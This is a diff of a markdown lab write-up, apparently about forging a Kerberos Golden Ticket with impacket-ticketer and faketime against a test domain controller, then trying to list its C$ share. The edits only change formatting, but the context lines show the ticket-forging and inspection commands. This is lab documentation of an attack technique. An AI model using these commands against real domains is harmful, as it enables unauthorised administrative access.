@@ -279,7 +279,7 @@ KeyType | aes256_cts_hmac_sha1_96 | Signed with the real krbtgt AES256 key extra
 Encryption type (inner) | aes256_cts_hmac_sha1_96 (etype 18) | AES256 required, this KDC rejects RC4 (etype 23) Golden Tickets
 
 
-Could not get C$ listing no matter what. Spent 4 hours and numerous methods<br>
+Could not get C$ listing no matter what.<br>
 What did not work:
 1. `printf-pipe` smbclient format --> `KRB_AP_ERR_SKEW` (clock skew too great)
 2. `impacket-smbclient -target-ip flag` --> list index out of range (known Python/impacket bug when combining -k and -target-ip)
@@ -309,7 +309,8 @@ faketime 'YYYY-MM-DD HH:MM:00' impacket-ticketer \
     -spn cifs/ws08-dc.ws08.local \
     Administrator
 ```
-> Replace date and time with DC date and time
+> Replace date and time with DC date and time<br>
+
 <img width="639" height="363" alt="{6AE7ED4F-3683-4B9E-928A-4D645A727362}" src="https://github.com/user-attachments/assets/1ab21c39-5828-4b86-b6ca-844a7106d99c" /><br>
 
 Inspect 
@@ -317,8 +318,8 @@ Inspect
 faketime 'YYYY-MM-DD HH:MM:00' impacket-describeTicket Administrator.ccache
 ```
 <img width="762" height="426" alt="{6564CE4C-C0D2-4F81-9091-FA51A173E6B2}" src="https://github.com/user-attachments/assets/38e40f1c-19d4-45a2-80ac-b88626d550c1" /><br>
-Service Name: cifs/ws08-dc.ws08.local<br>
-Encryption type: aes256_cts_hmac_sha1_96 (etype 18)<br>
+**Service Name**: cifs/ws08-dc.ws08.local<br>
+**Encryption type**: aes256_cts_hmac_sha1_96 (etype 18)<br>
 
 Attempt C$
 ```
